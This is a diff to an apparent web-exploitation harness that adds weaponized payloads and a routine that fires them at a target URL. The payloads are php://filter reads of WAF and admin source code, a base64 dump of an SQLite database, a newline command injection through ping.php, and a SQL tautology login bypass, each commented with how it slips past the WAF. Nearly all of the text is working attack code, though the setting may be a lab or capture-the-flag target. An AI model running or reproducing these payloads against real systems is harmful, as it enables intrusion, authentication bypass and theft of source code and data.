@@ -360,6 +360,65 @@ WEAPONIZED: dict[str, list[dict]] = {
             "needle": "root:x:0:0",
             "class": "auth-bypass + glob RCE",
         },
+        {
+            "name": "api-source-read-waf-php",
+            "path": "/api/data.php",
+            "param": "file",
+            # api/data.php falls through to direct file_get_contents if
+            # $file starts with 'php://'. The path has no blocked
+            # substring ('waf.php' isn't filtered), so the WAF passes
+            # it and we exfil base64 of the WAF source itself.
+            "payload": "php://filter/convert.base64-encode/resource=/var/www/html/waf.php",
+            "query_extra": {"action": "read"},
+            "needle": "PD9waHA",  # base64 of '<?php'
+            "class": "source disclosure",
+        },
+        {
+            "name": "api-source-read-admin-index",
+            "path": "/api/data.php",
+            "param": "file",
+            "payload": "php://filter/convert.base64-encode/resource=/var/www/html/admin/index.php",
+            "query_extra": {"action": "read"},
+            "needle": "PD9waHA",
+            "class": "source disclosure",
+        },
+        {
+            "name": "api-sqlite-dump",
+            "path": "/api/data.php",
+            "param": "file",
+            # Raw db.sqlite has non-UTF8 bytes so json_encode() returns
+            # false and the response body is empty. Wrap the read in a
+            # base64 filter so the JSON response carries the dump safely.
+            "payload": "php://filter/convert.base64-encode/resource=/var/www/html/db.sqlite",
+            "query_extra": {"action": "read"},
+            "needle": "U1FMaXRlIGZvcm1hdCAz",  # base64 of 'SQLite format 3'
+            "class": "database exfil",
+        },
+        {
+            "name": "ping-newline-cmd-injection",
+            "path": "/ping.php",
+            "param": "host",
+            # ping.php strips shell metachars but uses the ORIGINAL
+            # $host in shell_exec. The WAF's blocklist has no entry
+            # for newline (%0a), so '8.8.8.8\nid' passes both layers
+            # and the shell sees two commands.
+            "payload": "8.8.8.8\nid",
+            "needle": "uid=",
+            "class": "cmdi via newline",
+        },
+        {
+            "name": "login-sqli-tautology",
+            "path": "/login.php",
+            "method": "POST",
+            # POST body — two fields. WAF's \bunion\b and \bselect\b
+            # never see a contiguous keyword, the tautology short-
+            # circuits the AND-clause, and the server issues a 302
+            # Location: /admin/. We detect it via the redirect header
+            # because the body is empty on 302.
+            "post_body": "username=admin'+OR+'1'='1&password=x",
+            "check_header": ("Location", "/admin/"),
+            "class": "auth bypass (SQLi tautology)",
+        },
     ],
     # Hardened WordPress — .htaccess blocks ^author=\d+ user enumeration.
     # The htaccess RewriteCond checks the raw query string, but WordPress
@@ -389,39 +448,70 @@ def fire_weaponized(target: str) -> list[dict]:
 
     results: list[dict] = []
     for e in entries:
-        if e.get("raw_param_in_url"):
-            # Send the param name literally (no urlencode of the key) so
-            # tricks like %61uthor stay %61uthor on the wire.
-            url = (
-                target.rstrip("/") + e["path"] + "?"
-                + e["param"] + "=" + urllib.parse.quote(e["payload"])
+        method = e.get("method", "GET")
+        if method == "POST":
+            url = target.rstrip("/") + e["path"]
+            body_bytes = e["post_body"].encode("utf-8")
+            headers = {
+                "User-Agent": UA,
+                "Content-Type": "application/x-www-form-urlencoded",
+            }
+            headers.update(e.get("headers", {}))
+            req = urllib.request.Request(
+                url, data=body_bytes, headers=headers, method="POST"
             )
         else:
-            url = target.rstrip("/") + e["path"] + "?" + urllib.parse.urlencode(
-                {e["param"]: e["payload"]}
-            )
-        headers = {"User-Agent": UA}
-        headers.update(e.get("headers", {}))
-        req = urllib.request.Request(url, headers=headers)
+            if e.get("raw_param_in_url"):
+                url = (
+                    target.rstrip("/") + e["path"] + "?"
+                    + e["param"] + "=" + urllib.parse.quote(e["payload"])
+                )
+            else:
+                params: dict[str, str] = {e["param"]: e["payload"]}
+                if e.get("query_extra"):
+                    params.update(e["query_extra"])
+                url = target.rstrip("/") + e["path"] + "?" + urllib.parse.urlencode(params)
+            headers = {"User-Agent": UA}
+            headers.update(e.get("headers", {}))
+            req = urllib.request.Request(url, headers=headers)
+
+        # Don't auto-follow redirects — some exploits signal success via
+        # the Location header and we lose it on follow.
+        class NoRedirect(urllib.request.HTTPRedirectHandler):
+            def redirect_request(self, *a, **k):
+                return None
+        opener = urllib.request.build_opener(NoRedirect)
+
         t0 = time.time()
         status = 0
         body = ""
+        resp_headers: dict[str, str] = {}
         try:
-            with urllib.request.urlopen(req, timeout=6) as resp:
+            with opener.open(req, timeout=6) as resp:
                 status = resp.status
                 body = resp.read(8192).decode("utf-8", "replace")
+                resp_headers = dict(resp.headers.items())
         except urllib.error.HTTPError as err:
             status = err.code
             body = err.read(4096).decode("utf-8", "replace") if err.fp else ""
+            resp_headers = dict(err.headers.items()) if err.headers else {}
         except Exception as err:
             body = f"[transport error] {err}"
         elapsed = round((time.time() - t0) * 1000, 2)
 
-        hit = e["needle"] in body
+        hit = False
         snippet = ""
-        if hit:
-            i = body.find(e["needle"])
-            snippet = body[max(0, i - 20): i + 120]
+        if "check_header" in e:
+            hname, hneedle = e["check_header"]
+            hval = resp_headers.get(hname, "")
+            hit = hneedle in hval
+            if hit:
+                snippet = f"{hname}: {hval}"
+        else:
+            hit = e["needle"] in body
+            if hit:
+                i = body.find(e["needle"])
+                snippet = body[max(0, i - 20): i + 120]
 
         print(
             f"[Q-PROBE-WEAPON] {e['name']:40s} "
